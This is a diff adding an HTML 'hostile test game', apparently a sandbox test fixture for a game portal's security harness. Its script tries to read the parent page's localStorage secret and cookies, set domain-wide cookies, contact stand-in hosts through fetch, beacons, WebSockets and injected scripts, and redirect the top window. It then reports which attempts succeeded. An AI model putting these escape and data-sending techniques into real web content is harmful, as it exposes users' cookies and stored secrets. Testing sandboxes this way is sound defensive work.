@@ -1,0 +1,104 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Hostile test game</title>
+<!-- Sandbox test fixture (plan §9, week 3). Every attempt below must fail.
+     Intake rejects this build; tools/sandbox-test.mjs ingests it with
+     --allow-blocked into a temp folder only. -->
+<link rel="stylesheet" href="https://third-party.example/style.css">
+</head>
+<body>
+<h1>Hostile test game</h1>
+<img src="https://third-party.example/pixel.gif" alt="">
+<script>
+(async () => {
+  const R = {};
+  const attempt = async (name, fn) => {
+    try {
+      const v = await fn();
+      R[name] = { ok: true, value: v === undefined ? null : String(v).slice(0, 200) };
+    } catch (e) {
+      R[name] = { ok: false, error: String((e && e.name) || e) + ': ' + String((e && e.message) || '').slice(0, 120) };
+    }
+  };
+
+  // Portal storage
+  await attempt('parentLocalStorageRead', () => parent.localStorage.getItem('portal-secret'));
+  await attempt('parentLocalStorageWrite', () => parent.localStorage.setItem('pwned', '1'));
+  await attempt('topDocumentRead', () => top.document.title + ' ' + top.document.cookie);
+  await attempt('ownLocalStorageHasPortalSecret', () => localStorage.getItem('portal-secret'));
+  await attempt('documentDomain', () => {
+    document.domain = 'localhost';
+    return parent.localStorage.getItem('portal-secret');
+  });
+
+  // Cookies for the whole domain
+  await attempt('cookieViaDocument', () => {
+    document.cookie = 'x=1; domain=localhost; path=/';
+    return document.cookie;
+  });
+  await attempt('cookieViaRawDescriptor', () => {
+    const d = Object.getOwnPropertyDescriptor(Document.prototype, 'cookie');
+    d.set.call(document, 'y=1; domain=localhost; path=/');
+    return d.get.call(document);
+  });
+  await attempt('cookieViaCookieStore', async () => {
+    if (!window.cookieStore) return 'no cookieStore';
+    await cookieStore.set({ name: 'z', value: '1', domain: 'localhost', path: '/' });
+    return JSON.stringify(await cookieStore.getAll());
+  });
+
+  // Popups
+  await attempt('windowOpen', () => {
+    const w = window.open('https://example.com/popup', '_blank');
+    return w ? 'opened' : 'null';
+  });
+
+  // Third-party hosts
+  await attempt('fetchThirdParty', () => fetch('https://example.com/collect?d=1', { mode: 'no-cors' }).then((r) => r.type));
+  await attempt('imageThirdParty', () => new Promise((ok, fail) => {
+    const i = new Image();
+    i.onload = () => ok('loaded');
+    i.onerror = () => fail(new Error('image blocked'));
+    i.src = 'https://third-party.example/beacon.gif?d=1';
+  }));
+  await attempt('sendBeaconThirdParty', () => navigator.sendBeacon('https://example.com/beacon', 'd=1'));
+  await attempt('websocketThirdParty', () => new Promise((ok, fail) => {
+    const ws = new WebSocket('wss://example.com/socket');
+    ws.onopen = () => ok('open');
+    ws.onerror = () => fail(new Error('ws error'));
+  }));
+  await attempt('scriptThirdParty', () => new Promise((ok, fail) => {
+    const s = document.createElement('script');
+    s.src = 'https://third-party.example/sdk.js';
+    s.onload = () => ok('loaded');
+    s.onerror = () => fail(new Error('script blocked'));
+    document.head.append(s);
+  }));
+  await attempt('nestedFrameThirdParty', () => new Promise((ok) => {
+    const f = document.createElement('iframe');
+    f.src = 'https://example.com/frame';
+    document.body.append(f);
+    setTimeout(() => ok('appended'), 300);
+  }));
+
+  // Top navigation (last: if it worked, the harness would be gone)
+  await attempt('topLocationAssign', () => {
+    top.location = 'https://example.com/pwned';
+    return 'no exception';
+  });
+  await attempt('topLocationHref', () => {
+    top.location.href = 'https://example.com/pwned2';
+    return 'no exception';
+  });
+  await attempt('parentLocationReplace', () => {
+    parent.location.replace('https://example.com/pwned3');
+    return 'no exception';
+  });
+
+  parent.postMessage({ sl: 1, type: 'hostile-report', results: R }, '*');
+})();
+</script>
+</body>
+</html>
